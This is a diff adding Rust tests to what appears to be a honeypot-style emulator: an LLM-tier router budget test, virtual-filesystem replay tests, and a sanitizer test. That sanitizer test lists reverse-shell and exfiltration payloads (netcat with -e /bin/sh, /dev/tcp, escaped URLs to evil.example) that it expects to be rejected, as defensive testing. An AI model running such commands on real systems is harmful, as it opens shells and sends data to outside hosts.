@@ -438,9 +438,172 @@ fn test_vfs_builtin_persistence_and_quotas() {
     assert!(matches!(err, VfsQuotaError::PathDepthExceeded { .. }));
 }
 
+#[test]
+fn test_router_concurrent_overrun_not_masked_by_second_release() {
+    let mut router = RouterState::new(RouterLimits {
+        max_concurrent_t1: 2,
+        max_concurrent_t2: 0,
+        max_session_tokens_t1: 1_000,
+        max_session_tokens_t2: 0,
+        tier2_min_turn_depth: 10,
+    });
+
+    let (tier_a, res_a) = router.route_and_reserve("s1", ActorClass::AiAgent, 1, false, 500);
+    assert_eq!(tier_a, LlmTier::Tier1Local);
+    let res_a = res_a.expect("reservation A");
+
+    let (tier_b, res_b) = router.route_and_reserve("s1", ActorClass::AiAgent, 1, false, 500);
+    assert_eq!(tier_b, LlmTier::Tier1Local);
+    let res_b = res_b.expect("reservation B");
+
+    // Reservation A overruns the entire 1000-token cap (1500 actual).
+    router.release(res_a, 1_500);
+    assert_eq!(router.session_tokens_t1("s1"), 1_000);
+
+    // Releasing concurrent reservation B with a tiny actual spend must NOT erase A's overrun.
+    router.release(res_b, 10);
+    assert_eq!(router.session_tokens_t1("s1"), 1_000);
+    assert_eq!(router.active_t1(), 0);
+    assert_eq!(
+        router.route_and_reserve("s1", ActorClass::AiAgent, 1, false, 1),
+        (LlmTier::Tier0Deterministic, None)
+    );
+}
+
+#[test]
+fn test_passive_only_sanitizer_blocks_evasion_variants_and_non_http_schemes() {
+    let evasions = [
+        // Escaped slashes and unicode escapes (single and double escaped).
+        r#"{"url":"http:\/\/evil.example\/exfil"}"#,
+        r#"{"url":"http:\\/\\/evil.example\\/exfil"}"#,
+        r#"{"url":"http\u003a\u002f\u002fevil.example/exfil"}"#,
+        r#"{"url":"http\\u003a\\u002f\\u002fevil.example"}"#,
+        r#"\u006ecat 1.2.3.4 4444"#,
+        r#"/dev\u002ftcp\u002f1.2.3.4/4444"#,
+        // Non-HTTP(S) outbound URL schemes.
+        "ws://evil.example/socket",
+        "wss://evil.example/socket",
+        "ftp://evil.example/upload",
+        "gopher://evil.example/1payload",
+        "ws://127.0.0.1:8080/socket",
+        // Dangerous flags separated by intermediate flags.
+        "nc -lvnp 4444 -e /bin/sh",
+        "python3 -u -c 'import socket'",
+        "python3 -uc 'import socket'",
+        "bash -l -i",
+        "sh -l -i",
+        "/bin/sh -l -i",
+        "echo ok | nc -lvnp 4444 -e /bin/sh",
+    ];
+
+    for payload in evasions {
+        assert!(
+            PassiveOnlySanitizer::sanitize(payload, TEST_ORIGIN).is_err(),
+            "expected sanitizer to reject evasion: {payload:?}"
+        );
+    }
+
+    // Benign escaped slash targeting allowed origin still passes.
+    let same_origin_escaped = r#"{"verify":"http:\/\/127.0.0.1:8080\/api\/v2\/ok"}"#;
+    assert!(PassiveOnlySanitizer::sanitize(same_origin_escaped, TEST_ORIGIN).is_ok());
+
+    // Default SafeDeceptionPayload is strictly empty.
+    assert_eq!(SafeDeceptionPayload::default().as_str(), "");
+}
+
+#[test]
+fn test_vfs_base_replacement_replay_and_cp_mv_kind_safety() {
+    // 1. Replace base file /srv/app/.env with a directory and replay export_overlay().
+    let mut vfs_file_to_dir = VirtualFs::with_ubuntu_seed("canary", "nonce");
+    let mut cwd = "/".to_owned();
+    assert!(matches!(
+        vfs_file_to_dir.execute_builtin(&mut cwd, "rm /srv/app/.env"),
+        BuiltinResult::Handled(out) if out.exit_code == 0
+    ));
+    assert!(matches!(
+        vfs_file_to_dir.execute_builtin(&mut cwd, "mkdir /srv/app/.env"),
+        BuiltinResult::Handled(out) if out.exit_code == 0
+    ));
+    assert!(matches!(
+        vfs_file_to_dir.execute_builtin(&mut cwd, "echo inside > /srv/app/.env/item.txt"),
+        BuiltinResult::Handled(out) if out.exit_code == 0
+    ));
+    let deltas = vfs_file_to_dir.export_overlay();
+    let mut replayed = VirtualFs::with_ubuntu_seed("canary", "nonce");
+    replayed
+        .apply_deltas(&deltas)
+        .expect("file->dir base replacement replays cleanly");
+    assert_eq!(replayed, vfs_file_to_dir);
+
+    // 2. Replace base directory /srv/app with a file and replay export_overlay().
+    let mut vfs_dir_to_file = VirtualFs::with_ubuntu_seed("canary", "nonce");
+    assert!(matches!(
+        vfs_dir_to_file.execute_builtin(&mut cwd, "rm -r /srv/app"),
+        BuiltinResult::Handled(out) if out.exit_code == 0
+    ));
+    assert!(matches!(
+        vfs_dir_to_file.execute_builtin(&mut cwd, "echo replaced > /srv/app"),
+        BuiltinResult::Handled(out) if out.exit_code == 0
+    ));
+    let deltas2 = vfs_dir_to_file.export_overlay();
+    let mut replayed2 = VirtualFs::with_ubuntu_seed("canary", "nonce");
+    replayed2
+        .apply_deltas(&deltas2)
+        .expect("dir->file base replacement replays cleanly");
+    assert_eq!(replayed2, vfs_dir_to_file);
+
+    // 3. cp / mv cannot overwrite base dir with file or base file with dir, and cp -r / fails cleanly.
+    let mut vfs = VirtualFs::with_ubuntu_seed("canary", "nonce");
+    assert!(matches!(
+        vfs.execute_builtin(&mut cwd, "touch /tmp/app"),
+        BuiltinResult::Handled(out) if out.exit_code == 0
+    ));
+    assert!(matches!(
+        vfs.execute_builtin(&mut cwd, "cp /tmp/app /srv"),
+        BuiltinResult::Handled(out) if out.exit_code != 0
+    ));
+    assert!(matches!(
+        vfs.execute_builtin(&mut cwd, "mv /tmp/app /srv"),
+        BuiltinResult::Handled(out) if out.exit_code != 0
+    ));
+    assert!(vfs.read_file("/srv/app/.env").is_some());
+
+    assert!(matches!(
+        vfs.execute_builtin(&mut cwd, "mkdir /tmp/d"),
+        BuiltinResult::Handled(out) if out.exit_code == 0
+    ));
+    assert!(matches!(
+        vfs.execute_builtin(&mut cwd, "cp -r /tmp/d /srv/app/.env"),
+        BuiltinResult::Handled(out) if out.exit_code != 0
+    ));
+    assert!(matches!(
+        vfs.execute_builtin(&mut cwd, "mv /tmp/d /srv/app/.env"),
+        BuiltinResult::Handled(out) if out.exit_code != 0
+    ));
+    assert!(vfs.read_file("/srv/app/.env").is_some());
+
+    assert!(matches!(
+        vfs.execute_builtin(&mut cwd, "cp -r / /tmp/backup"),
+        BuiltinResult::Handled(out) if out.exit_code != 0
+    ));
+    assert!(matches!(
+        vfs.execute_builtin(&mut cwd, "ls /tmp/backupetc"),
+        BuiltinResult::Handled(out) if out.exit_code != 0
+    ));
+}
+
 fn arb_delta() -> impl Strategy<Value = VfsDelta> {
-    let path_strat = prop::collection::vec("[a-z0-9_]{1,4}", 0..20)
+    let generated_path = prop::collection::vec("[a-z0-9_]{1,4}", 0..20)
         .prop_map(|segs| format!("/{}", segs.join("/")));
+    let path_strat = prop_oneof![
+        3 => generated_path,
+        1 => prop::sample::select(vec![
+            "/srv/app".to_owned(),
+            "/srv/app/.env".to_owned(),
+            "/etc/hostname".to_owned(),
+            "/tmp/d".to_owned(),
+        ]),
+    ];
     prop_oneof![
         (path_strat.clone(), prop::collection::vec(any::<char>(), 0..128))
             .prop_map(|(path, chars)| VfsDelta::WriteFile {
@@ -472,6 +635,11 @@ proptest! {
         prop_assert!(vfs.overlay_inode_count() <= MAX_VFS_INODES);
         prop_assert!(vfs.overlay_bytes() <= MAX_VFS_OVERLAY_BYTES);
         prop_assert!(vfs.max_overlay_depth() <= MAX_VFS_PATH_DEPTH);
+
+        let exported = vfs.export_overlay();
+        let mut replayed = VirtualFs::with_ubuntu_seed("canary", "nonce");
+        prop_assert!(replayed.apply_deltas(&exported).is_ok());
+        prop_assert_eq!(replayed, vfs);
     }
 
     #[test]
